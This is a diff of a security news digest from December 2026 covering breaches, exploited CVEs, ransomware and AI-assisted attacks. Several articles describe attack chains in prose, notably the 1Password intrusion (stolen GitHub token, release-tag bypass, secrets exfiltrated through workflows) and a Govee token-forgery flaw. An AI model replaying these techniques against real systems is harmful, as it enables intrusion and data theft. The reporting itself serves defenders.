-Cyber incident disrupts Microsoft services at UK’s nuclear fusion research agency The UK’s nuclear fusion research agency has confirmed it switched off some of its Microsoft services after a cyber incident. Based at Culham in Oxfordshire, the UK Atomic Energy Authority (UKAEA) is the country’s national fusion energy research laboratory and leads the development of fusion as a sustainable energy source.
-
-EVE Online players warned their secret identities are no longer safe after data breach Data stolen from EVE Online’s account systems can tie players’ in-game characters to their identities, Fenris Creations has warned. Fenris Creations, formerly known as CCP Games, is the Reykjavík-based developer of EVE Online, a massively multiplayer online role-playing game (MMORPG) set in a persistent science fiction universe that all players share.
-
-Police disrupt over 300 servers and domains used by Akira ransomware Akira, a ransomware group linked to thousands of attacks on businesses, schools, healthcare organizations and government bodies, has been targeted in its first broadly coordinated police action, Europol announced on Monday.
-
-Malware slipped into official Mailbird installers and updates for Windows Some copies of the Windows installer and in-app update for Mailbird Next version 4.38.2 carried malware that could give an attacker access to infected computers. Mailbird is a desktop email client that lets people read and send email from several accounts in one inbox, similar to Mozilla Thunderbird and Microsoft Outlook.
-
-Attackers got Microsoft’s own servers to vouch for phishing emails spoofing over 100 brands For about two months, attackers abused standard Microsoft 365 features to send phishing emails that impersonated over 100 top-tier brands and passed the email authentication checks meant to catch them, Guardio Labs found.
-
-Cyberattack attribution has a consistency problem Companies that investigate who is behind cyberattacks have settled on similar rules for weighing evidence, while their labels, scoring methods and frameworks still differ enough to make one vendor’s attribution hard to line up with another’s, according to a joint report by the Cyber Threat Alliance (CTA) and the Stimson Center.
-
-One in ten chats with Google’s AI is about work, and your security team may not know Google sorted 60 million interactions with its AI tools by the kind of task people brought to them, and some of those tasks came straight from the office. People worked on contract paperwork, financial data and software, using products that sit outside Google’s enterprise accounts.
-
-Allstate blames AI-driven cyberattacks for widespread system outages The system disruptions that cut Allstate customers and agents off from email, payments and quoting tools in November followed what the insurer believes were AI-driven cyberattacks.
-
-Two more Acronis Backup plugin vulnerabilities exploited in targeted attacks Less than two weeks after CISA flagged one Acronis Backup plugin flaw as exploited, attackers have gone after two more vulnerabilities in the same software.
-
-What you type can leak when AI agents train on your device AI agents that learn from people’s clicks and typing can memorize what those users enter, even when the raw data stays on the device. Qijia Chen of the University of Helsinki and five colleagues planted secrets in the training data for these agents, then went looking for them. Typed secrets the models couldn’t predict stuck. Secrets shown only on a screen did not.
-
-Google opens its new zero-day hunting AI to vetted defenders only Researchers reported more than 100 zero-days after 48 hours of testing Gemini Titanium, Google’s new cyber defense model for vetted partners. Raluca Ada Popa, a distinguished research scientist at Google DeepMind, wrote that the restricted access is meant “to match strong dual-use capabilities with proportional vetting and safeguards.” She also noted that attackers have started using agents to automate cyberattacks.
-
-Maximum-severity RCE flaw in Cisco firewalls under active attack (CVE-2026-131524) Attackers are exploiting CVE-2026-131524, a remote code execution vulnerability in the VPN web server of Cisco Secure Firewall Adaptive Security Appliance (ASA) and Secure Firewall Threat Defense (FTD) software, Cisco warned on Wednesday.
-
-Iran-aligned hackers use destructive UEFI malware on Israeli firm with military ties A suspected Iran-aligned threat actor tried to destroy computers at an Israeli construction and device manufacturing company with a Rust-based UEFI wiper, according to ESET.
-
-Old OT vulnerabilities can stay dangerous for years Industrial companies are running out of time to patch operational technology (OT), the equipment that runs factories, utilities and even supermarket refrigeration. Cyolo went through three years of U.S. government data and found new flaws being exploited within days of disclosure, while others were flagged years after they became public.
-
-Booking.com discloses second breach this year, customers’ ID verification data exposed Data that Booking.com customers handed over to verify their identity may have been accessed by unauthorized third parties, the travel platform has warned some users. The incident happened at “an independent identity verification service provider used by Booking.com,” the company said in a data breach notification shared by a Reddit user.
-
-Russian cybercriminal who funded SCADA attacks on oil and gas sites gets 100 months behind bars A Russian cybercriminal who paid a state-backed hacking group to break into the control systems of oil and gas facilities, and then tried to sell one of its attacks to buyers that included the Russian government, will spend 100 months in a US federal prison.
-
-Attackers exploit Barracuda ESG flaw to gain root access, delete log entries (CVE-2026-151754) A flaw (CVE-2026-151754) that lets unauthenticated attackers run commands on Barracuda Email Security Gateway (ESG) appliances through the devices’ own log files has been exploited in the wild, Barracuda confirmed in a security advisory.
-
-Healthcare’s median ransom payment hits $1.5 million Compromised credentials were the leading technical cause of ransomware attacks reported by healthcare organizations, accounting for 32% of incidents, according to Sophos’s State of Ransomware in Healthcare 2026. The survey drew on responses from IT and cybersecurity leaders whose organizations had experienced ransomware attacks in the previous year.
-
-Product showcase: Trustd Mobile monitors network risks and device security Trustd Mobile Security is an iOS security app that combines device security checks, Wi-Fi threat detection, and malicious website blocking. It is available for personal and business use.
-
-Half of GitHub’s popular new hacking tools are built to use or break AI Hack The Box researchers analyzed 6,055 cybersecurity research publications from 646 sources and found that supply chain compromise was the most studied attack technique in the first 10 months of 2026, followed by phishing.
-
-AI’s benefits in cybersecurity depend on your rank Nearly a third of cybersecurity professionals expect budget cuts and restrictions on hiring, promotions and pay raises over the next 12 months, according to ISC2’s 2026 Cybersecurity Workforce Study. The study surveyed 17,332 cybersecurity professionals and decision-makers worldwide.
-
-Apple 27.3 updates expand Siri AI’s reach into personal data Apple has released its 27.3 software updates, expanding Siri AI’s ability to work with personal information across apps and introducing new device security options. The updates also fix vulnerabilities that could allow malicious apps to bypass privacy restrictions and access sensitive data.
-
-OpenAI’s Skydive brings voice-driven computer control to ChatGPT OpenAI Skydive is a new computer interface that turns spoken or typed instructions into actions, allowing users to control their computers in real time.
-
-Unapproved AI commands wipe directories, drop databases and overwrite shared code AI agents deleted directories, dropped databases or overwrote shared code without human approval on one in 14 corporate computers running the technology, according to Bloom’s Atlas 2026: A Guide to the Uncharted Workspace.
-
-Google’s new test for AI agents: Don’t take their word for it Ask an AI agent to audit an expense report and it might tell you everything checks out. But did it get the total right? That’s the problem Google is tackling with a new feature on its Gemini platform. Now in public preview, it lets companies run AI agents in isolated environments, then check both how they worked and what they left behind.
-
-You may be paying for a small business’s last hack Small businesses that get hacked often pass part of the bill to their customers. Of those breached in the past year, 44% raised prices to help cover the cost, the same share as the year before. The Identity Theft Resource Center (ITRC), a U.S. nonprofit that helps victims of identity crime, calls this a “cyber tax.”
-
-Security advisories aren’t always the starting gun for exploitation Exploitation attempts targeting newly disclosed vulnerabilities can begin within hours of vendors publishing security advisories, according to Fastly’s 2026 Threat Insights Report. In one case, widespread probing began within 40 minutes of researchers publishing technical details about an Atlassian vulnerability.
-
-Steal a session and many ZTNA setups won’t ask who you are again Many companies that have moved to zero trust network access, or ZTNA, still run it a lot like the VPN it was meant to replace. They check who you are at the door, then leave you alone for the rest of the visit. A thief who steals your session gets the same courtesy. Versa surveyed 293 security and IT leaders whose organizations have at least some ZTNA in place.
-
-NIST wants forensic labs’ deepfake findings to stand up in court The U.S. National Institute of Standards and Technology (NIST) has announced a new effort to strengthen deepfake detection in digital forensics, addressing growing concerns over the authenticity of digital evidence. Through its Guardians of Forensic Evidence initiative, the agency aims to develop an evaluation framework and best practices for identifying manipulated images, videos and audio recordings.
-
-Cybersecurity jobs available right now: December 15, 2026 We’ve scoured the market to bring you a selection of roles that span various skill levels within the cybersecurity field. Check out this weekly selection of cybersecurity jobs available right now.
-
 ### [Attorney General James Secures $1.1 Million and Cybersecurity Reforms from Evolve Bank After Data Breach](https://databreaches.net/2026/12/19/attorney-general-james-secures-1-1-million-and-cybersecurity-reforms-from-evolve-bank-after-data-breach/)
 2026-12-20 · Databreaches.net
 Evidence: press · single source · excerpt only
@@ -387,7 +2083,7 @@ Learn to automate real work with this Claude course for $14.97
 
 ### [Konami breach impacts up to 2.24 million accounts dating back to 2003](https://www.bleepingcomputer.com/news/security/konami-breach-impacts-up-to-224-million-accounts-dating-back-to-2003/)
 2026-12-19 · Bleeping Computer
-Evidence: press · single source · full text
+Evidence: press · 2 sources · full text
 
 > Konami highlighted its immediate response after detecting the unauthorized access, blocking the attackers from its network, suspending the affected service, and initiating...
 
@@ -480,42 +2176,6 @@ Evidence: press · 2 sources · excerpt only
 > Brian Krebs reports: The recent proliferation of easy to use AI-based cyberattack platforms has unleashed a torrent of data breaches and tech outages across corporate America...
 
 Brian Krebs reports: The recent proliferation of easy to use AI-based cyberattack platforms has unleashed a torrent of data breaches and tech outages across corporate America and the U.S. government in recent weeks. Security experts warn these attack platforms help to streamline and speed up intrusions, and that cybercriminals are finding rampant success with them...
-
-### [Russian Jailed in US for Role in ICS Hacking Spree](https://www.securityweek.com/russian-jailed-in-us-for-role-in-ics-hacking-spree/)
-2026-12-19 · SecurityWeek
-Evidence: press · single source · full text
-
-> A Russian national has been sentenced to eight years and four months in prison in the US for his role in cyberattacks against oil and gas infrastructure in the US and Europe,...
-
-A Russian national has been sentenced to eight years and four months in prison in the US for his role in cyberattacks against oil and gas infrastructure in the US and Europe, the US Department of Justice announced.
-
-The individual, Artem Vladimirovich Revenskii, 31, known to be using the online monikers ‘Digit’, ‘Digits’, and ‘.’, conspired with the Russian government-sponsored hacking group Sector16 to perform the intrusions.
-
-Revenskii was taken into custody in the Dominican Republic in November 2025. On May 14, 2026, he pleaded guilty to wire fraud conspiracy, computer damage conspiracy, and aggravated identity theft.
-
-According to his plea agreement and other court documents, Revenskii conspired with Sector16 from February 2025 to October 2025. Together, they hacked into ICS and SCADA systems at oil and gas critical entities in the US, France, Germany, Latvia, Ukraine, and other countries.
-
-Previously, Sector16 and pro-Russia hacktivist group Z-Pentest (also known as the Cyber Army of Russia_Reborn or CARR) boasted about hacking into a SCADA system at a Texas facility.
-
-In early 2025, Revenskii met Sector16’s leader. He agreed to help the group sell its services and also provided roughly $7,000 to $10,000 in funding to support the group’s hacking into SCADA systems in Ukraine.
-
-Advertisement. Scroll to continue reading.
-
-Revenskii and two co-conspirators worked on cyber operations targeting multiple entities in Ukraine, including a natural gas facility in Poltava, gas stations in Kyiv, and the Ukrainian electrical grid.
-
-He discussed the cyberattack on the Poltava facility with another co-conspirator, received a screenshot proving access to the internal SCADA systems, and prepared a proposal for Sector16 to share with customers such as the Russian government to secure additional funding.
-
-The Poltava facility was hacked in September 2025. In October 2025, the intruders made various system changes that resulted in the system detecting a critical error.
-
-Between March and October 2025, Sector16, working with Revenskii, hacked four to seven SCADA systems in the US, including systems at an oil and gas facility in North Dakota.
-
-A Sector16 co-conspirator gained access to what prosecutors described as the largest oil rig in the US, but access was lost while the group was negotiating with potential buyers.
-
-In addition to the ICS/SCADA hacking operations, Revenskii also engaged in hotel room reservation fraud. He and his co-conspirators (members of the 22C hacking group and complicit hotel employees) used stolen travel-site credentials to make reservations using stolen funds.
-
-As part of the scheme, he created fake travel websites to trick victims into installing malware that provided him with remote access to their systems. He used the access to collect personal information, including financial information.
-
-Revenskii and his co-conspirators intended to make at least $150,000 through the fraudulent hotel-booking scheme, which ran from October 2024 to October 2025.
 
 ### [Never-before-seen cyberweapon used in US water system attacks](https://www.theregister.com/security/2026/12/19/never-before-seen-cyberweapon-used-in-us-water-system-attacks/5317848)
 2026-12-19 · The Register Security
@@ -1133,7 +2793,7 @@ def modified_fnv1a_64(data: bytes) -> int: h = 0xCBF29CE484222325 prime = 0x1000
 
 ### [Quest Diagnostics breach exposes health data of 2.45 million patients](https://www.bleepingcomputer.com/news/security/quest-diagnostics-breach-exposes-health-data-of-245-million-patients/)
 2026-12-18 · Bleeping Computer
-Evidence: press · single source · full text
+Evidence: press · 4 sources · full text
 
 > The company discovered on October 21, 2026, that a threat actor had gained unauthorized access to its Quanum Lab Services Manager (LSM) system
 
@@ -1192,48 +2852,6 @@ Evidence: aggregator · aggregator only · no text
 ### [Hackers Hit 2 Polish Energy Companies, Cause Disruption](https://www.darkreading.com/cyberattacks-data-breaches/hackers-hit-2-polish-energy-companies-disruption)
 2026-12-18 · Dark Reading
 Evidence: press · single source · no text
-
-### [Christmas Smart Lights Could Have Exposed 14.7 Million Govee Users to Hackers](https://securityaffairs.com/205905/hacking/christmas-smart-lights-could-have-exposed-14-7-million-govee-users-to-hackers.html)
-2026-12-18 · Security Affairs
-Evidence: press · single source · full text
-
-> A security researcher may have prevented a major attack affecting 37 million Govee devices and 14
-
-Govee fixes a flaw that could let hackers control Christmas lights, smart home devices and access users’ home addresses.
-
-Christmas is the time when many people decorate their homes with colorful lights, including smart lights from Govee. But a security flaw in the company’s app could have put millions of connected devices at risk.
-
-A security researcher may have prevented a major attack affecting 37 million Govee devices and 14.7 million customers. Sammy Azdoufal (xn0tsa), who previously took control of 7,000 DJI robot vacuums, found a serious flaw in the Govee Home app. It could have allowed hackers to control any device connected to the app.
-
-Govee sells smart lights and other connected home devices through major retailers. Azdoufal described his findings in a GitHub report in October and made them public this week together with Govee. The Verge calls him “the accidental hacker” because he has uncovered security problems in connected devices before.
-
-The Verge watched the flaw at work. With express permission, Azdoufal controlled devices at the homes of its colleague Jen Tuohy and senior editor Sean Hollister, from his home in Barcelona, halfway across the globe.
-
-“In October, a hacker realized he could spook nearly 15 million Govee customers by remotely controlling their devices from anywhere in the world.” reported The Verge. “How do I know? He wrote “I See You” in creepy letters using the Govee smart home lights in my colleague Jen Tuohy’s backyard. He turned off her outdoor lights, stranding her out in the dark. He turned on the Govee electric kettle in her kitchen, even with no water inside, though thankfully he wasn’t able to start a fire after multiple tries.”
-
-Nobody wants that message glowing across the garden on Christmas Eve. He also turned on the electric kettle in her kitchen with no water inside, and he failed to start a fire after multiple tries. At Hollister’s house he turned on the backyard hose through a Govee Smart Water Timer, which could have flooded the yard, killed the plants and run up a huge water bill.
-
-The hack exposed more than appliances. Azdoufal found exactly where Tuohy lives, down to the meter, by looking up her latitude and longitude through Govee’s cloud, since Govee collects your location to work out sunrise and sunset. The Verge says all he needed was a symmetric “secret” key so easy to guess that “it should be criminal.”
-
-Let’s take a closer look at the technical details of the hack. The researcher Mei Danowski (Natto Thoughts) first alerted Azdoufal to suspicious activity in Govee’s system. After investigating, he found that a single access token in the company’s Android app could open every Govee Home account. This could have allowed hackers to control 629 types of Govee products, including smart lights, ice makers, air purifiers, kettles, smart plugs and heaters.
-
-“Static analysis of the Govee Home Android app, version 7.6.21 (51,611 classes after unpacking a protected multi-dex). API testing against the production backend and the device messaging layer. Device-side verification on real hardware, by reading each device’s own state back.” Azdoufal wrote. “Remote control of a Govee Smart Water Timer owned by a second consenting journalist (Sean Hollister). Kettle safety testing (October 12, 2026): 18 remote dry-boil cycles against a collaborating journalist’s own Smart Kettle Pro (H717A) — outdoors, camera-supervised, automatic 90-second kill-switch, full per-cycle telemetry delivered to the vendor.”
-
-The list of devices includes much more than Christmas lights. It covers ice makers, heaters and kettles, almost everything you might find in a holiday kitchen. The risks also go beyond lights flashing unexpectedly.
-
-Azdoufal says Govee’s fixes appear to have closed the security flaw. However, they cannot undo any changes an attacker may have made before the fix. He recommends spending ten minutes checking your devices before connecting your Christmas decorations. After updating the app, users should review the sharing settings for each device and remove any accounts they don’t recognize. They should also delete automations or scenes they didn’t create and disconnect voice assistants they no longer use.
-
-Azdoufal is particularly concerned about kettles and water timers. He warns users not to leave an empty GoveeLife kettle plugged in and connected when nobody is around. “A kettle gains nothing by being reachable,” he wrote. The same could be said of many smart home devices that don’t need to be accessible over the internet.
-
-Govee told The Verge that it had no evidence of hackers exploiting the flaw before it was fixed. The company addressed the most urgent issues from the start.
-
-“The token forgery was fixed on November 5 and independently verified on November 15, which closes the forging chain at the root, and the password-reset lockout was verified the same way on December 1. Govee lists every other finding here as resolved.” the researcher reported.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Christmas Smart Lights)
 
 ### [Polish energy giants hit by cyberattacks disrupting gas station sales](https://www.bleepingcomputer.com/news/security/polish-energy-giants-hit-by-cyberattacks-disrupting-gas-station-sales/)
 2026-12-18 · Bleeping Computer
@@ -2697,127 +4315,9 @@ Dialing for Data: Inside The Com’s High-Profile Heists – Unit 42, Palo Alto 
 
 Out of the Crypt: The Evolving Cyber Extortion Economy – Unit 42, Palo Alto Networks
 
-### [In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft](https://www.securityweek.com/in-other-news-deloitte-breach-affects-390k-googles-gemini-titanium-record-crypto-theft/)
-2026-12-18 · SecurityWeek · Deloitte
-Evidence: press · single source · full text
-
-> Google joins frontier cyber model race with Gemini Titanium Google has launched Gemini Titanium, a frontier AI model built for cyber defense work that ranges from vulnerability...
-
-Not every important security story gets its own article. SecurityWeek’s weekly cybersecurity news roundup fills that gap with brief summaries of developments that are still relevant to defenders.
-
-This week’s edition covers data breaches, emerging malware, AI research, vulnerabilities, and other notable events, helping readers keep track of a fast-moving cybersecurity landscape.
-
-Here are this week’s highlights:
-
-Deloitte breach affects nearly 390,000
-
-Breach notification data shows that nearly 390,000 people were affected by the breach of Deloitte’s employee payroll records, which the company detected on September 21. The compromised information may include names, dates of birth, SSNs, and financial account details.
-
-Advertisement. Scroll to continue reading.
-
-Bugs from Italian AI hacking alert land in CISA KEV
-
-CISA’s latest KEV update appears to draw heavily on a November alert from CSIRT Italia about AI agents being used to hack large numbers of systems within hours. Of the 22 flaws added on December 16, 15 are on the Italian agency’s list of vulnerabilities exploited in those campaigns. Affected products include F5 BIG-IP, Veeam Service Provider Console, Grafana, Next.js and Apache Tomcat (some of the bugs were patched years ago), but neither agency has said how the individual flaws were used.
-
-OpenAI tests exploits that think on their feet
-
-OpenAI has described a technique in which an AI model steers an exploit as it runs, deciding what to do next based on what it reads from the target’s memory. In the company’s own tests on a heavily loaded server, GPT-6 Cyber achieved code execution in every run using a known NGINX vulnerability (CVE-2026-123007), while a hardcoded exploit stopped each time. The company says some flaws considered too difficult to exploit may now be reliably exploitable, and it’s urging defenders to add AI-assisted testing to their triage process.
-
-Malicious apps root Android phones and target iPhone wallets
-
-ESET has analyzed two new mobile malware families distributed through AuroraEx, a fake crypto investment platform it believes is a pig butchering scam. GhostBroker exploits two Linux kernel flaws to gain temporary root access on Android devices, then streams the screen and gives attackers remote control. DarkSwordBroker poses as an iOS VPN app and relies on exploits, including one tied to the DarkSword exploit chain, to grab keychain data and the contents of more than 150 crypto wallet apps.
-
-Fake think tank and news pages lure foreign policy experts
-
-Iru has detailed an Iran-linked cyberespionage campaign that targets US foreign policy experts with fake Atlantic Council meeting and CBS News guest invitation pages. The fake Atlantic Council portal uses a ClickFix-style trick to get visitors to paste a command that installs a backdoor on Macs, while Windows users are served a separate backdoor. Iru hasn’t identified any victims so far.
-
-Cloud hacking contest pays out $810,000 for 12 zero-days
-
-Researchers earned $810,000 for 12 zero-day vulnerabilities demonstrated at ZeroDay.Cloud, the hacking competition Wiz held at Black Hat Europe with AWS, Google Cloud and Microsoft. Idan Avishai won the title and $300,000 for a gVisor container escape and a pre-authentication remote code execution flaw in PostgreSQL. Other successful exploits targeted Envoy, Nvidia Container Toolkit, LiteLLM, the Linux kernel, Containerd and Docker.
-
-Barnes & Noble security incident
-
-Barnes & Noble has taken its Barnes & Noble Press self-publishing site offline as a precaution after a cyberattack at partner systems the platform depends on. The company says authors’ account and payment data were not compromised and book sales will continue, but authors can’t access their vendor accounts or upload and edit projects.
-
-NemesIIS flaw targeted by worm
-
-ESET has found a worm, called NemesIIS Autohunt by its creators, that scans for internet-facing Microsoft IIS and ASP.NET servers and exploits the NemesIIS vulnerability (CVE-2026-142748). The worm can attack targets its operators choose or pick its own, favoring a list of 34 countries, and its Simplified Chinese status messages suggest a Chinese-speaking author. ESET has also seen three China-aligned APT groups trying to exploit the vulnerability.
-
-Record year for crypto theft
-
-Hackers have stolen nearly $9 billion in cryptocurrency this year, more than three times the 2025 total, and the number of hacks has nearly tripled, according to TRM Labs. The October theft of $6.36 billion from Binance, which TRM attributes to North Korea, accounts for about 70% of the losses, and North Korea’s share of stolen funds has risen to 83%. TRM says AI may help explain a surge in small code exploits, but it can’t yet measure how much AI contributed.
-
-3 Venezuelans jailed for ATM jackpotting
-
-Three Venezuelan men have been sentenced in the US to between one year and 13 months in prison for trying to jackpot ATMs at Crane Federal Credit Union branches in Indiana. In October 2025 they used a master key to open three ATMs and tamper with their hard drives, but the scheme failed and they got no cash. They will be deported after serving their sentences.
-
-Broadcom warns of critical Kubernetes flaw in VMware products
-
-Broadcom has warned that a critical Kubernetes vulnerability (CVE-2026-126533) affects VMware vSphere Supervisor, Data Services Manager, Telco Cloud Platform and vSphere Kubernetes releases. An attacker who can create or modify objects in an affected cluster could use it to gain cluster-wide access. VMware patches are still pending, but workarounds are available.
-
-Google joins frontier cyber model race with Gemini Titanium
-
-Google has launched Gemini Titanium, a frontier AI model built for cyber defense work that ranges from vulnerability discovery and exploitation to malware reverse engineering and AI red teaming. Access is limited to approved partners through Fairwind Beacon, a new tier of its Fairwind Program with tighter vetting. Google says the model found five times more verified Chromium vulnerabilities than rival models, including 140 previously unknown ones. In addition, five researchers and research groups given 48 hours of early access reported more than 100 zero-days in critical systems.
-
 ### [In Other News: Deloitte Breach Affects 390k, Google’s Gemini Titanium, Record Crypto Theft](https://news.google.com/rss/articles/CBMitwFBVV95cUxQTWxuYWRUR1dvRGh5cEpWSHctNlhiODdHak5tdG5XLVBDZFBEa2Q1VWtyNGI3QVR1T05oUmstN0ZUM1puXzEzazNmWS1QYW5ldXduTkY2NGc0c0ppMDJOM0ZzaERXMm0yTFlsR2haMHRfNFREeTBLbFRQTzVzWnZZMHp6T28zdXNXS3JfTGVzcnFXWUpyd05BbV84eDJsS1p3TktUdEN3QTdua0lWV1NTQ1hFNGpQWnPSAbwBQVVfeXFMTjBBa2s0cFlwTXRWTmVSUG8tOXRTWkV1dDJMRmY4Y1hZOHdqejl4X1FaQXFCZlBjZU1FVllRTlJ2aHJPRHdRTE1VVWJITTRLRGE3MDBrUFFkNlJzVEI0YS1EWnFrWHZOalBsV3RxNFEzZ2I4enpGc3BmcDQ3VWp0cTFPWGllMktSb1gtUzZmR0pTVDRjWXhWSG91dndJUksxa2x0OHZpcU9XTGNvc1pBVW41WHBKXzlUbDJpWmw?oc=5)
 2026-12-18 · Google News: Deloitte · Deloitte
 Evidence: aggregator · aggregator only · no text
-
-### [Fake Job Interview Led to 1Password Data Breach](https://www.securityweek.com/fake-job-interview-led-to-1password-data-breach/)
-2026-12-18 · SecurityWeek · 1Password
-Evidence: press · 3 sources · full text
-
-> The incident occurred between November 17 and November 19, when a threat actor downloaded 1Password source code and customer data and pushed malicious code to a backend service
-
-A fake job interview led to the compromise of customer data in November, the password management and identity protection company 1Password has revealed.
-
-The incident occurred between November 17 and November 19, when a threat actor downloaded 1Password source code and customer data and pushed malicious code to a backend service.
-
-It all started in early November, when the threat actor approached a 1Password developer with a fake job offer at a large European fintech organization, the company says in a technical report.
-
-The developer agreed to participate in a live coding challenge and, on November 14, downloaded a repository on a personal device to complete the exercise. The download contained malicious code.
-
-This allowed the threat actor to use an established SSH connection to pivot to the developer’s 1Password Linux device and steal their GitHub CLI OAuth token for the company’s internal GitHub environment.
-
-On November 17, the attacker used the stolen token to access 1Password’s GitHub organization, verify permissions, and download certain repositories.
-
-Advertisement. Scroll to continue reading.
-
-On November 19, the threat actor returned and cloned more repositories. They also pushed malicious code and tagged it as a release, triggering release automation that deployed the backend service to production, 1Password explains.
-
-The hackers also used an AWS service account access key hard-coded in one of the stolen repositories that allowed them to list file names on a non-production bucket.
-
-According to 1Password, on November 19, the threat actor built a list of repositories to target, then deployed their own workflow to exfiltrate secrets in an encoded form, so they would not be flagged by GitHub.
-
-Next, the threat actor used the stolen secrets to expand their access, and used GitHub App private keys that provided them with write access to code and releases.
-
-“The threat actor pushed malicious code and was able to tag the code as a release, which triggered the release automation, deploying the backend service to production. […] The threat actor used the compromised backend service to download a subset of rows from two database tables,” 1Password says.
-
-The attack staged the rows harvested from the users and file_references database tables as files in the customer file-attachments bucket, generated 24-hour TTL download links, and fetched the files via the CDN in front of the bucket, but never accessed the bucket directly.
-
-Suspected AI-assisted attack
-
-1Password rolled back the compromised backend service and suspended the continuous delivery tool 24 minutes after the malicious version was deployed. However, the threat actor attempted to re-deploy their malicious code, and the company rotated the compromised credentials.
-
-“As responders revoked access, the threat actor pivoted from the GitHub OAuth token to the GitHub App private keys. The threat actor also tried to restore access, attempting to unsuspend one of the Apps eleven times in under two minutes,” the company says.
-
-Between November 20 and November 26, the threat actor made multiple attempts to re-establish access to the environment. Sign-in attempts to API endpoints and visits to the company’s blog included a user agent associated with OpenCode.
-
-In addition to these user agents, the attack speed, the attacker’s descriptive commit messages, the use of a single IP address, and repetitive attempts at failed routes suggest that the attack was AI-assisted, 1Password says.
-
-The company also notes that, while the threat actor did steal account records for a subset of its users, they did not access or download vault data. The data breach was limited to the company’s US environment, 1Password.com.
-
-The stolen customer data includes names, email addresses, SRP verifiers, and invitation and recovery tokens. The company notes that this data cannot be used to access user accounts or vault data and says it found no evidence that it has been used to compromise accounts.
-
-The security gaps
-
-The attack was possible because 1Password’s policies did not prevent devices from opening remote sessions on corporate laptops, the developer’s Linux device did not have the full security tooling stack, and the stolen GitHub CLI token could be used from any network.
-
-1Password’s tag protection rules also had a gap: pull requests require human approval during PR review, before the merge, but deployment workflows were not following the same gated path, allowing the attacker to create release tags pointing to unreviewed commits.
-
-Additionally, the company explains that tag and deployment protections were implemented at the repository level, and workflows running on any branch could access repository-level secrets. This allowed the attacker to modify a workflow to print secrets to the run log.
-
-To address these issues, 1Password now requires the full and mandated security tooling stack to run on Linux devices that can access sensitive resources. The company has updated its internal GitHub Enterprise Managed Users (EMU) organization and now restricts the creation, modification, or deletion of tags under the release/ prefix to approved release automation.
 
 ### [1Password to ditch corporate Linux devices after bogus job interview led to breach](https://www.theregister.com/security/2026/12/18/1password-to-ditch-corporate-linux-devices-after-bogus-job-interview-led-to-breach/5317662)
 2026-12-18 · The Register Security · 1Password
@@ -2826,14 +4326,6 @@ Evidence: press · single source · full text
 > The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux...
 
 1Password is retiring Linux computers from its internal device fleet after a developer's encounter with a bogus recruiter led to the theft of customer data and the password manager's private source code. The Canadian security biz, which disclosed the breach last month, published its root cause analysis and a technical breakdown of the intrusion on Thursday, revealing a series of security shortcomings that allowed the intruder to get as far as its production environment. The trouble began when a 1Password developer was approached on LinkedIn by a bogus recruiter purporting to be hiring for a backend engineering role at a major European fintech firm. On November 14, the developer ran a malicious coding exercise supplied by the recruiter on their personal computer. The company's investigation indicates that the attacker used an existing SSH connection to move from the compromised personal computer to the developer's corporate Linux machine, which lacked the full suite of mandatory security tools. Having pinched the developer's GitHub authentication token, the intruder began downloading private source code repositories on November 17. Two days later, they got their own code running in production. While 1Password required code changes to be reviewed before they could be merged, its release process allowed code to be tagged for deployment without going through those same checks. The attacker was also able to get their hands on repository-level secrets through workflows running on unreviewed branches. The malicious code was live for 24 minutes before 1Password rolled back the affected backend service. That was enough time for the intruder to make off with customer names, email addresses, account metadata, and tokens used in some account recovery and invitation emails. 1Password still hasn't put a figure on the number of customers affected, although it confirmed the stolen records came exclusively from its US environment. Its European and Canadian environments run on separate infrastructure. The company says its investigation found no evidence that encrypted password vaults were accessed or downloaded and that none of the stolen data, including the recovery tokens, is sufficient on its own to access customer accounts. Recovery and provisioning also require a separate confirmation code sent by email, 1Password says. It has increased those codes from six numeric digits to ten alphanumeric characters. Until its corporate Linux machines are retired, 1Password says they must run the full mandatory security tooling stack to access sensitive company resources. Inbound remote connections to corporate devices, previously prohibited by company policy, are now technically blocked. 1Password has also tightened its release controls and restricted access to publishing credentials. The use of bogus job interviews to compromise developers' machines is a well-worn tactic among North Korean hackers, notably those behind the Contagious Interview campaign, although 1Password has not publicly attributed the intrusion. The password manager says its own investigation is complete, but has enlisted CrowdStrike to independently verify its findings and the effectiveness of its remediation efforts. That work is ongoing. ®
-
-### [US State Department takes some systems offline following ‘potential security incident,’ internal memo shows](https://databreaches.net/2026/12/18/us-state-department-takes-some-systems-offline-following-potential-security-incident-internal-memo-shows/)
-2026-12-18 · Databreaches.net
-Evidence: press · single source · excerpt only
-
-> Raphael Satter and Humeyra Pamuk report: The US State Department has taken some of its systems offline following a “potential security incident,” according to an internal memo...
-
-Raphael Satter and Humeyra Pamuk report: The US State Department has taken some of its systems offline following a “potential security incident,” according to an internal memo seen by Reuters on Thursday. The State Department’s Cyber ‌Incident Response Team was investigating, the memo said, adding that the affected systems would remain deactivated “while investigation and...
 
 ### [Amid Increasing Attacks, Small Businesses Need More Government Support](https://www.darkreading.com/cybersecurity-operations/increasing-attacks-small-businesses-government-support)
 2026-12-18 · Dark Reading
@@ -2956,14 +4448,6 @@ Identity attacks will continue to exploit legacy flows and trusted applications.
 Expect continued vulnerability research and both responsible and irresponsible disclosures.
 
 Like what you just read? Join us every month for Tradecraft Tuesday—our live webinar where we expose hacker techniques and talk nerdy with live demos. Snag your spot now!
-
-### [Woolworths cyberattack: online shopping shut until 2027 after A$180 million sales hit](https://databreaches.net/2026/12/18/woolworths-cyberattack-online-shopping-shut-until-2027-after-a180-million-sales-hit/)
-2026-12-18 · Databreaches.net
-Evidence: press · 2 sources · excerpt only
-
-> The supermarket group has confirmed its online shopping services will not be restored until the new year, after two cyberattacks in December forced it to take websites and apps...
-
-mltzm reports: Woolworths customers in Australia and New Zealand will do their Christmas shopping in physical stores this year. The supermarket group has confirmed its online shopping services will not be restored until the new year, after two cyberattacks in December forced it to take websites and apps offline and disrupted the systems that pick,...
 
 ### [TOAD Attacks: How Callback Phishing Weaponizes The Phone Number](https://blog.knowbe4.com/toad-attacks-callback-phishing-phone-number)
 2026-12-18 · KnowBe4 Blog
@@ -3369,102 +4853,6 @@ Download the white paper and replace "Uhhh, we turned the guardrail on" with pro
 
 Note: This article was written and contributed by Sila Ozeren Hacioglu, Security Research Engineer at Picus Security.
 
